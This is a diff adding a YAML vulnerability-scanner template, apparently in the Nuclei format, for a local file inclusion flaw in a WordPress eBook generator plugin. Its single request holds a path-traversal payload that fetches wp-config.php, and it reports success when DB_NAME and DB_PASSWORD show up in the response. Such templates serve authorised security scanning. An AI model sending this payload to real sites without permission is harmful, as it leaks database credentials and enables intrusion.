@@ -1,0 +1,30 @@
+id: aspose-file-download
+info:
+  name: Wordpress Aspose Cloud eBook Generator - Local File Inclusion
+  severity: high
+  tags:
+  - aspose
+  - ebook
+  - wpscan
+  - wordpress
+  - wp-plugin
+  - lfi
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/wp-content/plugins/aspose-cloud-ebook-generator/aspose_posts_exporter_download.php?file=../../../wp-config.php'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: and
+    words:
+    - DB_NAME
+    - DB_PASSWORD
+  - type: status
+    status:
+    - 200
+fingerprint:
+  technologies:
+  - wordpress
